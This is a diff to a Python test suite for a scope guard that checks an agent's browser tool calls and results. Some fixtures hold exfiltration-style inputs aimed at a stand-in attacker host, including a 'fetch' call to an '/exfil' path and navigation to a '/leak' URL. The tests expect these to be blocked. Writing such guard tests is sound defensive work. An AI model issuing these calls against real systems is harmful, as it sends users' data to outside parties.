@@ -789,7 +789,15 @@ def test_post_result_quarantines_mcp_list_blocks_and_excessive_nesting(eng: Path
     _assert_blocked(
         check_browser_post_result(
             "browser_exec",
-            f'[{{"html": "<a href=\\"{EVIL}/leak\\">x</a>"}}]',
+            f'[{{"output": "Navigated to {EVIL}/leak"}}]',
+            str(eng),
+        ),
+        "quarantined",
+    )
+    _assert_blocked(
+        check_browser_post_result(
+            "browser_exec",
+            f'[{{"url": "{EVIL}/leak"}}]',
             str(eng),
         ),
         "quarantined",
@@ -807,5 +815,61 @@ def test_post_result_quarantines_mcp_list_blocks_and_excessive_nesting(eng: Path
             {"expression": f"fetch('{EVIL}/exfil')"},
             str(eng),
         ),
+        "out of scope",
+    )
+
+
+def test_post_result_allows_in_scope_html_with_relative_links_svg_xmlns_and_passive_hrefs(
+    eng: Path,
+) -> None:
+    html_doc = (
+        '<a href="/login">Login</a>'
+        '<a href="#main">Skip</a>'
+        '<form action="/pay"></form>'
+        '<svg xmlns="http://www.w3.org/2000/svg"></svg>'
+        '<a href="https://github.com/org/repo">GitHub</a>'
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_get_html",
+            {"url": f"{IN_SCOPE}/", "html": html_doc},
+            str(eng),
+        )
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_snapshot",
+            {"url": f"{IN_SCOPE}/", "snapshot": html_doc},
+            str(eng),
+        )
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_exec",
+            {"success": True, "output": '<a href="/account">Account</a>'},
+            str(eng),
+        )
+    )
+    _assert_allowed(
+        check_browser_post_result(
+            "browser_navigate",
+            {"url": f"{IN_SCOPE}/", "redirect_chain": ["/login"]},
+            str(eng),
+        )
+    )
+
+
+def test_pre_call_allows_enum_action_on_computer_use_and_browser_tab_but_blocks_urls(
+    eng: Path,
+) -> None:
+    _assert_allowed(check_browser_pre_call("computer_use", {"action": "screenshot"}, str(eng)))
+    _assert_allowed(check_browser_pre_call("browser_tab", {"action": "list"}, str(eng)))
+    _assert_allowed(check_browser_pre_call("browser_click", {"action": "click"}, str(eng)))
+    _assert_blocked(
+        check_browser_pre_call("computer_use", {"action": f"{EVIL}/x"}, str(eng)),
+        "out of scope",
+    )
+    _assert_blocked(
+        check_browser_pre_call("browser_tab", {"action": f"{EVIL}/x"}, str(eng)),
         "out of scope",
     )
